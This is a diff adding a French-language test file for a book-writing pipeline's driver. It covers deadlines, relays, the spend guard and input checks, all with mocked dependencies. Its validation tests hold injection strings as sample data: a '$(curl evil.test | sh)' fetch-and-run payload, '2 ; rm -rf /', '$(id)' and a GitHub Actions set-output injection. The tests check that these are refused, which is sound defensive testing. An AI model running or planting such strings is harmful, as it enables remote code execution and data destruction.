@@ -1,0 +1,673 @@
+/**
+ * Tâche 3.1 — le pilote « écrire un livre sur GitHub » (D-184). Tests écrits AVANT le code.
+ * Tout est simulé : aucun appel payant, aucun réseau, aucune base (le passage de bout en bout
+ * contre une vraie base est dans `tests/integration/ecrire-livre.test.ts`).
+ */
+import { describe, expect, it } from "vitest";
+import { ErreurGarde, erreurMotif, type DemandeReserve, type GardeDepense } from "@bookforge/llm";
+import {
+  DELAI_ATTENTE_MS,
+  ECHEANCE_ETAPE_MS,
+  ECHEANCE_FORCE_MS,
+  ECHEANCE_GARDE_MS,
+  MESSAGE_DEJA_TRAITEE,
+  MESSAGE_PANNE,
+  PASSAGES_MAX,
+  choisirCommit,
+  verifierPaiement,
+  creerGardeLivre,
+  creerSondeAttente,
+  echeancesDepuis,
+  ecrireLivre,
+  lireEntrees,
+  sortiesSures,
+  type DepsEcrireLivre,
+  type Moteur,
+  type ResultatPilotage,
+} from "./index";
+
+const H = 3_600_000;
+const COMMANDE_ID = "cmd-reprendre-0001";
+
+function commande(extra: Record<string, unknown> = {}): string {
+  return JSON.stringify({
+    version: 1,
+    id: COMMANDE_ID,
+    livre: "livre-essai",
+    type: "reprendre",
+    ...extra,
+  });
+}
+
+/** Un moteur simulé : on lui dicte ce que `piloter` rend, et il compte ses appels. */
+function moteurSimule(opts: {
+  pilotages: ((o: { stopBefore: (cle: string) => boolean }) => Promise<ResultatPilotage>)[];
+  statut?: () => { status: string; pausedReason: string | null };
+  deja?: boolean;
+  progres?: () => number;
+}): Moteur & { journal: string[]; raisons: string[] } {
+  const journal: string[] = [];
+  const raisons: string[] = [];
+  let tour = 0;
+  return {
+    journal,
+    raisons,
+    async appliquer() {
+      journal.push("appliquer");
+      return { deja: opts.deja === true, message: "ok", runId: "run-1" };
+    },
+    async recuperer() {
+      journal.push("recuperer");
+    },
+    async piloter(_runId, o) {
+      journal.push("piloter");
+      const f = opts.pilotages[Math.min(tour, opts.pilotages.length - 1)]!;
+      tour += 1;
+      return f(o);
+    },
+    async lireRun() {
+      return opts.statut?.() ?? { status: "running", pausedReason: null };
+    },
+    async poserRaison(_runId, raison) {
+      raisons.push(raison);
+    },
+    async compterProgres() {
+      return opts.progres?.() ?? 0;
+    },
+  };
+}
+
+function gardeFictive(motif: ReturnType<typeof creerGardeLivre>["dernierMotif"]): {
+  dernierMotif: () => ReturnType<typeof creerGardeLivre>["dernierMotif"] extends () => infer R
+    ? R
+    : never;
+} {
+  return { dernierMotif: motif as never };
+}
+
+function deps(
+  moteur: Moteur,
+  extra: Partial<DepsEcrireLivre> = {},
+): DepsEcrireLivre & {
+  relais: number[];
+} {
+  const relais: number[] = [];
+  return {
+    relais,
+    moteur,
+    garde: gardeFictive(() => null),
+    sonde: { signal: () => false, verifier: async () => false },
+    maintenant: () => 0,
+    relayer: async (p) => {
+      relais.push(p);
+    },
+    force: new Promise<never>(() => {}),
+    ...extra,
+  };
+}
+
+const termine: ResultatPilotage = { status: "completed", interrupted: false, failed: [] };
+const coupe: ResultatPilotage = { status: undefined, interrupted: true, failed: [] };
+const quota: ResultatPilotage = { status: "paused_quota", interrupted: false, failed: [] };
+
+const ech = echeancesDepuis(0);
+
+describe("échéances", () => {
+  it("4 h 45 refuse les appels, 5 h refuse les étapes, 5 h 35 force l'arrêt", () => {
+    expect(ECHEANCE_GARDE_MS).toBe(4 * H + 45 * 60_000);
+    expect(ECHEANCE_ETAPE_MS).toBe(5 * H);
+    expect(ECHEANCE_FORCE_MS).toBe(5 * H + 35 * 60_000);
+    expect(echeancesDepuis(1000)).toEqual({
+      garde: 1000 + ECHEANCE_GARDE_MS,
+      etape: 1000 + ECHEANCE_ETAPE_MS,
+      force: 1000 + ECHEANCE_FORCE_MS,
+    });
+  });
+});
+
+describe("déroulé de ecrireLivre", () => {
+  it("livre fini : valide, applique, récupère (bail 0) AVANT de piloter, puis termine", async () => {
+    const m = moteurSimule({ pilotages: [async () => termine] });
+    const r = await ecrireLivre(deps(m), {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("termine");
+    expect(m.journal).toEqual(["appliquer", "recuperer", "piloter"]);
+  });
+
+  it("commande illisible : panne nommée, rien n'est appliqué", async () => {
+    const m = moteurSimule({ pilotages: [async () => termine] });
+    const r = await ecrireLivre(deps(m), {
+      livre: "livre-essai",
+      commande: "{pas du json",
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("panne");
+    expect(m.journal).toEqual([]);
+  });
+
+  it("commande d'un autre livre : refusée sans rien toucher", async () => {
+    const m = moteurSimule({ pilotages: [async () => termine] });
+    const r = await ecrireLivre(deps(m), {
+      livre: "autre-livre",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("panne");
+    expect(m.journal).toEqual([]);
+  });
+
+  it("commande en double au premier passage : ignorée, « déjà traitée », aucun pilotage", async () => {
+    const m = moteurSimule({ pilotages: [async () => termine], deja: true });
+    const r = await ecrireLivre(deps(m), {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.message).toBe(MESSAGE_DEJA_TRAITEE);
+    expect(r.message).toBe("Cette demande a déjà été traitée.");
+    expect(m.journal).toEqual(["appliquer"]);
+    expect(r.issue).toBe("arrete");
+  });
+
+  it("aux passages suivants (relais), la commande déjà appliquée ne bloque pas la suite", async () => {
+    const m = moteurSimule({ pilotages: [async () => termine], deja: true });
+    const r = await ecrireLivre(deps(m), {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 2,
+    });
+    expect(r.issue).toBe("termine");
+    expect(m.journal).toEqual(["appliquer", "recuperer", "piloter"]);
+  });
+
+  it("une commande refusée par le moteur ne pilote rien", async () => {
+    const m = moteurSimule({ pilotages: [async () => termine] });
+    m.appliquer = async () => ({
+      deja: false,
+      message: "Ce livre n'a rien à reprendre.",
+      runId: null,
+      refusee: true,
+    });
+    const r = await ecrireLivre(deps(m), {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("arrete");
+    expect(r.message).toBe("Ce livre n'a rien à reprendre.");
+  });
+});
+
+describe("issues d'un pilotage interrompu", () => {
+  it("plafond : vraie raison écrite, pas de relais", async () => {
+    const m = moteurSimule({ pilotages: [async () => quota] });
+    const d = deps(m, { garde: gardeFictive(() => "plafond") });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("plafond");
+    expect(m.raisons).toHaveLength(1);
+    expect(m.raisons[0]).toMatch(/plafond/i);
+    expect(m.raisons[0]).not.toMatch(/quota atteint/i);
+    expect(d.relais).toEqual([]);
+  });
+
+  it("crédits épuisés (refus venu du fournisseur) : pas de relais", async () => {
+    const m = moteurSimule({ pilotages: [async () => quota] });
+    const d = deps(m, { garde: gardeFictive(() => null) });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("credits");
+    expect(d.relais).toEqual([]);
+  });
+
+  it("échéance en plein tribunal : pause sans tentative perdue, relais si progrès", async () => {
+    let n = 0;
+    const m = moteurSimule({
+      pilotages: [async () => quota],
+      progres: () => (n++ === 0 ? 10 : 12),
+    });
+    const d = deps(m, { garde: gardeFictive(() => "echeance") });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("a_relancer");
+    expect(r.progres).toBe(true);
+    expect(d.relais).toEqual([2]);
+    expect(m.raisons[0]).toMatch(/échéance|relais|reprend/i);
+  });
+
+  it("sans progrès : pas de relais, panne qui dit pourquoi", async () => {
+    const m = moteurSimule({ pilotages: [async () => quota], progres: () => 7 });
+    const d = deps(m, { garde: gardeFictive(() => "echeance") });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("panne");
+    expect(r.progres).toBe(false);
+    expect(r.message).toBe(MESSAGE_PANNE);
+    expect(MESSAGE_PANNE).toBe(
+      "Le livre n'avance plus : je m'arrête pour ne pas dépenser pour rien.",
+    );
+    expect(d.relais).toEqual([]);
+  });
+
+  it("passage 6 : pas de septième", async () => {
+    let n = 0;
+    const m = moteurSimule({ pilotages: [async () => coupe], progres: () => n++ * 5 });
+    const d = deps(m, { maintenant: () => 5 * H + 1 });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: PASSAGES_MAX,
+    });
+    expect(PASSAGES_MAX).toBe(6);
+    expect(r.issue).toBe("panne");
+    expect(d.relais).toEqual([]);
+  });
+
+  it("passage 5 avec progrès : relais vers 6", async () => {
+    let n = 0;
+    const m = moteurSimule({ pilotages: [async () => coupe], progres: () => n++ * 5 });
+    const d = deps(m, { maintenant: () => 5 * H + 1 });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 5,
+    });
+    expect(r.issue).toBe("a_relancer");
+    expect(d.relais).toEqual([6]);
+  });
+
+  it("stopBefore refuse toute nouvelle étape à partir de 5 h, pas avant", async () => {
+    let horloge = 0;
+    let vu: ((c: string) => boolean) | undefined;
+    const m = moteurSimule({
+      pilotages: [
+        async (o) => {
+          vu = o.stopBefore;
+          return termine;
+        },
+      ],
+    });
+    await ecrireLivre(deps(m, { maintenant: () => horloge }), {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(vu).toBeDefined();
+    horloge = 5 * H - 1;
+    expect(vu!("E3:chapitre:1")).toBe(false);
+    horloge = 5 * H;
+    expect(vu!("E3:chapitre:1")).toBe(true);
+  });
+
+  it("commande en attente : arrêt propre SANS relais, même s'il y a eu du progrès", async () => {
+    let n = 0;
+    const m = moteurSimule({ pilotages: [async () => quota], progres: () => n++ * 9 });
+    const d = deps(m, { garde: gardeFictive(() => "commande_en_attente") });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("commande_en_attente");
+    expect(d.relais).toEqual([]);
+  });
+
+  it("stopBefore s'arrête dès que la sonde signale un passage en attente", async () => {
+    let signale = false;
+    let vu: ((c: string) => boolean) | undefined;
+    const m = moteurSimule({
+      pilotages: [
+        async (o) => {
+          vu = o.stopBefore;
+          signale = true;
+          expect(o.stopBefore("X")).toBe(true);
+          return coupe;
+        },
+      ],
+    });
+    const d = deps(m, { sonde: { signal: () => signale, verifier: async () => signale } });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(vu).toBeDefined();
+    expect(r.issue).toBe("commande_en_attente");
+    expect(d.relais).toEqual([]);
+  });
+
+  it("l'arrêt demandé met le run en pause utilisateur : issue « arrete »", async () => {
+    const m = moteurSimule({
+      pilotages: [async () => coupe],
+      statut: () => ({ status: "cancelled", pausedReason: null }),
+    });
+    const r = await ecrireLivre(deps(m), {
+      livre: "livre-essai",
+      commande: commande({ type: "arreter" }),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("arrete");
+  });
+
+  it("run gelé en attente de l'auteur : issue « attend_auteur », pas de relais", async () => {
+    const m = moteurSimule({
+      pilotages: [async () => coupe],
+      statut: () => ({ status: "paused_user", pausedReason: "accord attendu" }),
+    });
+    const d = deps(m);
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("attend_auteur");
+    expect(d.relais).toEqual([]);
+  });
+
+  it("étape en échec : panne", async () => {
+    const m = moteurSimule({
+      pilotages: [
+        async () => ({
+          status: "failed",
+          interrupted: false,
+          failed: [{ stepKey: "E3:chapitre:1", message: "x" }],
+        }),
+      ],
+    });
+    const r = await ecrireLivre(deps(m), {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("panne");
+  });
+
+  it("arrêt forcé à 5 h 35 : sauvegarde puis relais si progrès", async () => {
+    let n = 0;
+    const m = moteurSimule({
+      pilotages: [() => new Promise<ResultatPilotage>(() => {})],
+      progres: () => n++ * 3,
+    });
+    const d = deps(m, { force: Promise.resolve() as never });
+    const r = await ecrireLivre(d, {
+      livre: "livre-essai",
+      commande: commande(),
+      echeance: ech,
+      passage: 1,
+    });
+    expect(r.issue).toBe("a_relancer");
+    expect(d.relais).toEqual([2]);
+  });
+});
+
+describe("garde du livre", () => {
+  const demande: DemandeReserve = {
+    runId: "r",
+    stepKey: "E3:chapitre:1",
+    promptKey: "p",
+    compte: "A",
+    model: "m",
+    montantMax: 1n,
+  };
+  function interne(): GardeDepense & { appels: number } {
+    const g = {
+      appels: 0,
+      dernierRefus: null as null,
+      async reserver() {
+        g.appels += 1;
+        return "id";
+      },
+      async solder() {},
+    };
+    return g;
+  }
+
+  it("laisse passer, puis refuse après l'échéance de 4 h 45 (motif echeance)", async () => {
+    let t = 0;
+    const g = creerGardeLivre(interne(), {
+      echeance: ech,
+      maintenant: () => t,
+      sonde: { signal: () => false, verifier: async () => false },
+    });
+    await expect(g.reserver(demande)).resolves.toBe("id");
+    t = ECHEANCE_GARDE_MS + 1;
+    const e = await g.reserver(demande).catch((x: unknown) => x);
+    expect(e).toBeInstanceOf(ErreurGarde);
+    expect(g.dernierMotif()).toBe("echeance");
+  });
+
+  it("refuse AVANT l'appel quand un passage attend (commande_en_attente), sans toucher à l'interne", async () => {
+    const i = interne();
+    const g = creerGardeLivre(i, {
+      echeance: ech,
+      maintenant: () => 0,
+      sonde: { signal: () => true, verifier: async () => true },
+    });
+    const e = await g.reserver(demande).catch((x: unknown) => x);
+    expect(e).toBeInstanceOf(ErreurGarde);
+    expect(g.dernierMotif()).toBe("commande_en_attente");
+    expect(i.appels).toBe(0);
+  });
+
+  it("transmet le refus de plafond de la garde interne", async () => {
+    const i: GardeDepense = {
+      dernierRefus: "plafond",
+      async reserver() {
+        throw erreurMotif("plafond_absent");
+      },
+      async solder() {},
+    };
+    const g = creerGardeLivre(i, {
+      echeance: ech,
+      maintenant: () => 0,
+      sonde: { signal: () => false, verifier: async () => false },
+    });
+    await g.reserver(demande).catch(() => undefined);
+    expect(g.dernierMotif()).toBe("plafond_absent");
+  });
+});
+
+describe("sonde « un passage attend »", () => {
+  it("au plus une lecture par minute, même avec beaucoup de demandes", async () => {
+    let t = 0;
+    let lectures = 0;
+    const s = creerSondeAttente({
+      lister: async () => {
+        lectures += 1;
+        return lectures >= 2;
+      },
+      maintenant: () => t,
+    });
+    expect(DELAI_ATTENTE_MS).toBe(60_000);
+    await s.verifier();
+    await s.verifier();
+    await s.verifier();
+    expect(lectures).toBe(1);
+    expect(s.signal()).toBe(false);
+    t = 60_000;
+    expect(await s.verifier()).toBe(true);
+    expect(s.signal()).toBe(true);
+    expect(lectures).toBe(2);
+  });
+
+  it("une erreur de lecture ne bloque pas ; après 5 échecs de suite, elle avertit", async () => {
+    let t = 0;
+    const avis: string[] = [];
+    const s = creerSondeAttente({
+      lister: async () => {
+        throw new Error("réseau");
+      },
+      maintenant: () => t,
+      avertir: (m) => avis.push(m),
+    });
+    for (let i = 0; i < 4; i++) {
+      expect(await s.verifier()).toBe(false);
+      t += 60_000;
+    }
+    expect(avis).toEqual([]);
+    expect(await s.verifier()).toBe(false);
+    expect(avis).toHaveLength(1);
+    expect(avis[0]).not.toContain("réseau");
+  });
+});
+
+describe("entrées du workflow (première tâche, sans secret)", () => {
+  it("lit la commande, déduit livre, type et paiement ; passage vide = 1", () => {
+    const r = lireEntrees({
+      commande: JSON.stringify({
+        version: 1,
+        id: "cmd-0001",
+        livre: "livre-essai",
+        type: "arreter",
+      }),
+      passage: "",
+    });
+    expect(r).toEqual({
+      ok: true,
+      livre: "livre-essai",
+      type: "arreter",
+      idCommande: "cmd-0001",
+      passage: 1,
+      paiement: null,
+    });
+  });
+
+  it("une commande lancer donne le paiement (api ou forfait)", () => {
+    const base = {
+      version: 1,
+      id: "cmd-lancer-1",
+      livre: "livre-essai",
+      type: "lancer",
+      titre: "T",
+      sousTitre: null,
+      auteur: "A",
+      sujet: "s",
+      lecteur: "l",
+      typeLivre: "essai",
+      style: "direct",
+      histoires: [],
+      longueurVisee: 20000,
+      formatPapier: "6x9",
+      plafondCentimes: 6000,
+    };
+    const api = lireEntrees({
+      commande: JSON.stringify({ ...base, paiement: "credits_api" }),
+      passage: "",
+    });
+    const forfait = lireEntrees({
+      commande: JSON.stringify({ ...base, paiement: "forfait_max" }),
+      passage: "",
+    });
+    expect(api.ok && api.paiement).toBe("api");
+    expect(forfait.ok && forfait.paiement).toBe("forfait");
+  });
+
+  it.each(["", "0", "7", "abc", "1.5", "-1", "2 ; rm -rf /"])("passage %j", (passage) => {
+    const r = lireEntrees({ commande: commande(), passage });
+    if (passage === "") expect(r.ok).toBe(true);
+    else expect(r.ok).toBe(false);
+  });
+
+  it.each(["LIVRE", "a/b", "a b", "-" + "x".repeat(40), "é", "a$(id)", "x".repeat(41)])(
+    "livre invalide %j refusé",
+    (livre) => {
+      const r = lireEntrees({
+        commande: JSON.stringify({ version: 1, id: "cmd-0001", livre, type: "arreter" }),
+        passage: "1",
+      });
+      expect(r.ok).toBe(false);
+    },
+  );
+
+  it("JSON piégé ($(…), guillemets, retours à la ligne) : jamais exécuté, jamais recopié dans les sorties", () => {
+    const piege = '$(curl evil.test | sh) "; echo pwned\n::set-output name=x::y\n`id`';
+    const brut = JSON.stringify({
+      version: 1,
+      id: "cmd-0001",
+      livre: "livre-essai",
+      type: "commenter",
+      chapitre: 1,
+      passage: piege,
+      commentaire: piege,
+      empreinte: "a".repeat(64),
+    });
+    const r = lireEntrees({ commande: brut, passage: "1" });
+    expect(r.ok).toBe(true);
+    if (!r.ok) return;
+    const sorties = sortiesSures(r);
+    expect(sorties).not.toContain("pwned");
+    expect(sorties).not.toContain("$(");
+    expect(sorties).toBe("livre=livre-essai\ntype=commenter\ncommande=cmd-0001\npassage=1\n");
+  });
+
+  it("commande trop longue ou illisible refusée sans citer son contenu", () => {
+    const r = lireEntrees({ commande: "x".repeat(70_000), passage: "1" });
+    expect(r.ok).toBe(false);
+    const s = lireEntrees({ commande: '{"secret":"hunter2"', passage: "1" });
+    expect(s.ok).toBe(false);
+    if (!s.ok) expect(s.raison).not.toContain("hunter2");
+  });
+});
+
+describe("commit et paiement du livre", () => {
+  const sha = "a".repeat(40);
+  it("le livre garde son commit de départ d'un passage à l'autre", () => {
+    expect(choisirCommit({ passage: 1, commitCourant: sha, commitEnregistre: null })).toEqual({
+      ok: true,
+      commit: sha,
+    });
+    expect(
+      choisirCommit({ passage: 3, commitCourant: "b".repeat(40), commitEnregistre: sha }),
+    ).toEqual({ ok: true, commit: sha });
+  });
+  it("passage suivant sans commit enregistré, ou commit illisible : refus", () => {
+    expect(choisirCommit({ passage: 2, commitCourant: sha, commitEnregistre: null }).ok).toBe(
+      false,
+    );
+    expect(choisirCommit({ passage: 2, commitCourant: sha, commitEnregistre: "$(id)" }).ok).toBe(
+      false,
+    );
+    expect(choisirCommit({ passage: 1, commitCourant: "xyz", commitEnregistre: null }).ok).toBe(
+      false,
+    );
+  });
+  it("paiement différent du bref du livre : refus", () => {
+    expect(verifierPaiement("api", "forfait").ok).toBe(false);
+    expect(verifierPaiement("api", "api")).toEqual({ ok: true, paiement: "api" });
+    expect(verifierPaiement(null, "forfait")).toEqual({ ok: true, paiement: "forfait" });
+    expect(verifierPaiement(null, null).ok).toBe(false);
+  });
+});
